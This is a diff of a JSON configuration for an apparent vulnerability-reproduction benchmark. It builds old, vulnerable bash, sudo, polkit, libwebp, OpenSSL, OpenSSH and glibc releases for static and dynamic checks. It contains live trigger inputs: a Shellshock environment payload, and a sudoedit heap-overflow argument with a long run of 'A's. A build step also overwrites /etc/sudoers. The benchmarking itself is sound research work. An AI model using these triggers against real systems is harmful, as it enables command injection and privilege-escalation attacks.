@@ -21,12 +21,28 @@
         ],
         "artifact_container": "/tmp/bash-4.3/bash"
       },
-      "static_symbols": ["parse_and_execute", "initialize_shell_variables"],
+      "static_symbols": [
+        "parse_and_execute",
+        "initialize_shell_variables"
+      ],
       "observe": {
-        "breakpoints": [{"kind": "function", "name": "parse_and_execute"}],
-        "arguments": ["-c", "echo BENCH_OK"],
-        "environment": {"x": "() { :;}; echo VULN_SHELLSHOCK"},
-        "expect_stdout_contains": ["VULN_SHELLSHOCK", "BENCH_OK"],
+        "breakpoints": [
+          {
+            "kind": "function",
+            "name": "parse_and_execute"
+          }
+        ],
+        "arguments": [
+          "-c",
+          "echo BENCH_OK"
+        ],
+        "environment": {
+          "x": "() { :;}; echo VULN_SHELLSHOCK"
+        },
+        "expect_stdout_contains": [
+          "VULN_SHELLSHOCK",
+          "BENCH_OK"
+        ],
         "expect_symbol": "parse_and_execute"
       },
       "note": "动态检查直接验证环境变量注入是否到达命令执行；不依赖利用链。"
@@ -40,18 +56,44 @@
       "class": "heap buffer overflow",
       "source": "https://www.sudo.ws/dist/sudo-1.9.5p1.tar.gz",
       "license": "ISC",
-      "artifact": "sudo-1.9.5p1",
+      "artifact": "sudoedit",
       "build": {
         "verified": true,
-        "apt": ["zlib1g-dev", "libpam0g-dev"],
+        "apt": [
+          "zlib1g-dev",
+          "libpam0g-dev"
+        ],
         "steps": [
           "cd /tmp && rm -rf sudo-1.9.5p1 sudo-1.9.5p1.tar.gz && curl -fsSL --max-time 120 https://www.sudo.ws/dist/sudo-1.9.5p1.tar.gz -o sudo-1.9.5p1.tar.gz && tar xzf sudo-1.9.5p1.tar.gz",
-          "cd /tmp/sudo-1.9.5p1 && ./configure --without-pam --disable-nls --disable-shared && make -j4"
+          "cd /tmp/sudo-1.9.5p1 && ./configure --without-pam --disable-nls --disable-shared && make -j4",
+          "cp /tmp/sudo-1.9.5p1/src/sudo /tmp/sudo-1.9.5p1/sudoedit",
+          "printf 'root ALL=(ALL) ALL\\n' > /etc/sudoers && chmod 440 /etc/sudoers"
         ],
-        "artifact_container": "/tmp/sudo-1.9.5p1/src/sudo"
+        "artifact_container": "/tmp/sudo-1.9.5p1/sudoedit"
       },
-      "static_symbols": ["sudoers_lookup", "sudoers_policy_main"],
-      "note": "已知 PoC 需要 argv[0]=sudoedit 与长参数；动态复现需要专用启动器，当前只做静态基准。"
+      "static_symbols": [
+        "sudoers_lookup",
+        "sudoers_policy_main"
+      ],
+      "note": "实测：拒绝服务级堆破坏。可执行文件必须以 sudoedit 为 basename 启动；最小 /etc/sudoers 用于让程序走到 sudoers_lookup。观察在 SIGABRT 结束。",
+      "observe": {
+        "breakpoints": [
+          {
+            "kind": "function",
+            "name": "main"
+          }
+        ],
+        "arguments": [
+          "-s",
+          "\\",
+          "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA"
+        ],
+        "environment": {},
+        "expect_outcome": "signaled",
+        "expect_exit_status_nonzero": true,
+        "duration_ms": 8000,
+        "max_events": 3
+      }
     },
     {
       "id": "sudo-1.8.30-pwfeedback",
@@ -65,14 +107,20 @@
       "artifact": "sudo-1.8.30",
       "build": {
         "verified": true,
-        "apt": ["zlib1g-dev", "libpam0g-dev"],
+        "apt": [
+          "zlib1g-dev",
+          "libpam0g-dev"
+        ],
         "steps": [
           "cd /tmp && rm -rf sudo-1.8.30 sudo-1.8.30.tar.gz && curl -fsSL --max-time 120 https://www.sudo.ws/dist/sudo-1.8.30.tar.gz -o sudo-1.8.30.tar.gz && tar xzf sudo-1.8.30.tar.gz",
           "cd /tmp/sudo-1.8.30 && ./configure --without-pam --disable-nls --disable-shared && make -j4"
         ],
         "artifact_container": "/tmp/sudo-1.8.30/src/sudo"
       },
-      "static_symbols": ["sudoers_lookup", "tgetpass"],
+      "static_symbols": [
+        "sudoers_lookup",
+        "tgetpass"
+      ],
       "note": "触发需要 pwfeedback 配置与交互式 tty；当前只做静态基准。"
     },
     {
@@ -87,14 +135,22 @@
       "artifact": "pkexec-0.105",
       "build": {
         "verified": true,
-        "apt": ["libglib2.0-dev", "libexpat1-dev", "libpam0g-dev", "intltool"],
+        "apt": [
+          "libglib2.0-dev",
+          "libexpat1-dev",
+          "libpam0g-dev",
+          "intltool"
+        ],
         "steps": [
           "cd /tmp && rm -rf polkit-0.105 polkit-0.105.tar.gz && curl -fsSL --max-time 120 https://www.freedesktop.org/software/polkit/releases/polkit-0.105.tar.gz -o polkit-0.105.tar.gz && tar xzf polkit-0.105.tar.gz",
           "cd /tmp/polkit-0.105 && ./configure --build=aarch64-unknown-linux-gnu --with-os-type=redhat --prefix=/tmp/nemesis-polkit --disable-polkitd --disable-gtk-doc --disable-man-pages --disable-nls --enable-introspection=no && make -j4"
         ],
         "artifact_container": "/tmp/polkit-0.105/src/programs/.libs/pkexec"
       },
-      "static_symbols": ["log_message", "main"],
+      "static_symbols": [
+        "log_message",
+        "main"
+      ],
       "note": "动态运行需要 in-tree libpolkit 共享库（LD_LIBRARY_PATH），且触发需要 argc=0 启动器；当前只做静态基准。"
     },
     {
@@ -116,11 +172,23 @@
         ],
         "artifact_container": "/tmp/libwebp-1.3.1/examples/dwebp"
       },
-      "static_symbols": ["BuildHuffmanTable", "VP8LDecodeImage"],
+      "static_symbols": [
+        "BuildHuffmanTable",
+        "VP8LDecodeImage"
+      ],
       "observe": {
-        "breakpoints": [{"kind": "function", "name": "main"}],
-        "arguments": ["-h"],
-        "expect_stdout_contains": ["Usage: dwebp"],
+        "breakpoints": [
+          {
+            "kind": "function",
+            "name": "main"
+          }
+        ],
+        "arguments": [
+          "-h"
+        ],
+        "expect_stdout_contains": [
+          "Usage: dwebp"
+        ],
         "expect_symbol": "main"
       },
       "note": "动态检查只验证解码器可启动；CVE 触发需要专门构造的 lossless WebP 样本。"
@@ -137,14 +205,18 @@
       "artifact": "openssl-1.0.1f",
       "build": {
         "verified": false,
-        "apt": ["perl"],
+        "apt": [
+          "perl"
+        ],
         "steps": [
           "cd /tmp && rm -rf openssl-1.0.1f openssl-1.0.1f.tar.gz && curl -fsSL --max-time 120 https://www.openssl.org/source/old/1.0.1/openssl-1.0.1f.tar.gz -o openssl-1.0.1f.tar.gz && tar xzf openssl-1.0.1f.tar.gz",
           "cd /tmp/openssl-1.0.1f && ./Configure linux-generic64 no-shared no-asm && make -j4"
         ],
         "artifact_container": "/tmp/openssl-1.0.1f/apps/openssl"
       },
-      "static_symbols": ["tls1_process_heartbeat"],
+      "static_symbols": [
+        "tls1_process_heartbeat"
+      ],
       "note": "1.0.1 的 Configure 早于 aarch64 支持；linux-generic64 是否可构建取决于当前工具链。动态验证需要 TLS 心跳客户端。"
     },
     {
@@ -159,14 +231,19 @@
       "artifact": "openssl-1.1.1k",
       "build": {
         "verified": true,
-        "apt": ["perl"],
+        "apt": [
+          "perl"
+        ],
         "steps": [
           "cd /tmp && rm -rf openssl-1.1.1k openssl-1.1.1k.tar.gz && curl -fsSL --max-time 120 https://www.openssl.org/source/old/1.1.1/openssl-1.1.1k.tar.gz -o openssl-1.1.1k.tar.gz && tar xzf openssl-1.1.1k.tar.gz",
           "cd /tmp/openssl-1.1.1k && ./config no-shared no-tests && make -j4"
         ],
         "artifact_container": "/tmp/openssl-1.1.1k/apps/openssl"
       },
-      "static_symbols": ["sm2_decrypt", "EVP_PKEY_decrypt"],
+      "static_symbols": [
+        "sm2_decrypt",
+        "EVP_PKEY_decrypt"
+      ],
       "note": "静态符号名随版本；若 stripped 或内联，符号检查会失败，属预期。"
     },
     {
@@ -181,14 +258,18 @@
       "artifact": "openssl-1.1.1m",
       "build": {
         "verified": true,
-        "apt": ["perl"],
+        "apt": [
+          "perl"
+        ],
         "steps": [
           "cd /tmp && rm -rf openssl-1.1.1m openssl-1.1.1m.tar.gz && curl -fsSL --max-time 120 https://www.openssl.org/source/old/1.1.1/openssl-1.1.1m.tar.gz -o openssl-1.1.1m.tar.gz && tar xzf openssl-1.1.1m.tar.gz",
           "cd /tmp/openssl-1.1.1m && ./config no-shared no-tests && make -j4"
         ],
         "artifact_container": "/tmp/openssl-1.1.1m/apps/openssl"
       },
-      "static_symbols": ["BN_mod_sqrt"],
+      "static_symbols": [
+        "BN_mod_sqrt"
+      ],
       "note": "该 CVE 是可达性极低的无限循环；动态检查需要畸形证书，当前只做静态基准。"
     },
     {
@@ -203,14 +284,20 @@
       "artifact": "sshd-7.7p1",
       "build": {
         "verified": false,
-        "apt": ["zlib1g-dev", "libssl-dev"],
+        "apt": [
+          "zlib1g-dev",
+          "libssl-dev"
+        ],
         "steps": [
           "cd /tmp && rm -rf openssh-7.7p1 openssh-7.7p1.tar.gz && curl -fsSL --max-time 120 https://cdn.openbsd.org/pub/OpenBSD/OpenSSH/portable/openssh-7.7p1.tar.gz -o openssh-7.7p1.tar.gz && tar xzf openssh-7.7p1.tar.gz",
           "cd /tmp/openssh-7.7p1 && ./configure --without-pam --with-privsep-path=/tmp/nemesis-ssh/var/empty && make -j4"
         ],
         "artifact_container": "/tmp/openssh-7.7p1/sshd"
       },
-      "static_symbols": ["auth_password", "auth2_password"],
+      "static_symbols": [
+        "auth_password",
+        "auth2_password"
+      ],
       "build_note": "7.7p1 不支持 OpenSSL 3 头文件；执行器当前是 OpenSSL 3，构建需先准备 1.1.1 工具链。"
     },
     {
@@ -225,14 +312,20 @@
       "artifact": "ssh-7.1p2",
       "build": {
         "verified": false,
-        "apt": ["zlib1g-dev", "libssl-dev"],
+        "apt": [
+          "zlib1g-dev",
+          "libssl-dev"
+        ],
         "steps": [
           "cd /tmp && rm -rf openssh-7.1p2 openssh-7.1p2.tar.gz && curl -fsSL --max-time 120 https://cdn.openbsd.org/pub/OpenBSD/OpenSSH/portable/openssh-7.1p2.tar.gz -o openssh-7.1p2.tar.gz && tar xzf openssh-7.1p2.tar.gz",
           "cd /tmp/openssh-7.1p2 && ./configure --without-pam --with-privsep-path=/tmp/nemesis-ssh/var/empty && make -j4"
         ],
         "artifact_container": "/tmp/openssh-7.1p2/ssh"
       },
-      "static_symbols": ["ssh_packet_read", "roaming"],
+      "static_symbols": [
+        "ssh_packet_read",
+        "roaming"
+      ],
       "build_note": "与 7.7p1 相同，旧版客户端需要旧 OpenSSL 头文件。"
     },
     {
@@ -247,14 +340,23 @@
       "artifact": "libc-2.17",
       "build": {
         "verified": false,
-        "apt": ["gawk", "bison", "make", "gcc", "g++"],
+        "apt": [
+          "gawk",
+          "bison",
+          "make",
+          "gcc",
+          "g++"
+        ],
         "steps": [
           "cd /tmp && rm -rf glibc-2.17 glibc-2.17.tar.gz && curl -fsSL --max-time 180 https://ftp.gnu.org/gnu/glibc/glibc-2.17.tar.gz -o glibc-2.17.tar.gz && tar xzf glibc-2.17.tar.gz",
           "mkdir -p /tmp/glibc-2.17/build && cd /tmp/glibc-2.17/build && ../configure --prefix=/tmp/nemesis-glibc --disable-profile --without-gd --without-cvs && make -j4"
         ],
         "artifact_container": "/tmp/glibc-2.17/build/libc.so"
       },
-      "static_symbols": ["__gethostbyname_r", "__nss_hostname_digits_dots"],
+      "static_symbols": [
+        "__gethostbyname_r",
+        "__nss_hostname_digits_dots"
+      ],
       "build_note": "完整 glibc 构建在 aarch64 + 新工具链上通常失败；建议用对应发行版的旧包。"
     },
     {
@@ -269,14 +371,23 @@
       "artifact": "libc-2.26",
       "build": {
         "verified": false,
-        "apt": ["gawk", "bison", "make", "gcc", "g++"],
+        "apt": [
+          "gawk",
+          "bison",
+          "make",
+          "gcc",
+          "g++"
+        ],
         "steps": [
           "cd /tmp && rm -rf glibc-2.26 glibc-2.26.tar.gz && curl -fsSL --max-time 180 https://ftp.gnu.org/gnu/glibc/glibc-2.26.tar.gz -o glibc-2.26.tar.gz && tar xzf glibc-2.26.tar.gz",
           "mkdir -p /tmp/glibc-2.26/build && cd /tmp/glibc-2.26/build && ../configure --prefix=/tmp/nemesis-glibc26 --disable-profile --without-gd --without-cvs && make -j4"
         ],
         "artifact_container": "/tmp/glibc-2.26/build/libc.so"
       },
-      "static_symbols": ["__realpath", "getcwd"],
+      "static_symbols": [
+        "__realpath",
+        "getcwd"
+      ],
       "build_note": "完整 glibc 构建在 aarch64 + 新工具链上通常失败；建议用对应发行版的旧包。"
     }
   ]
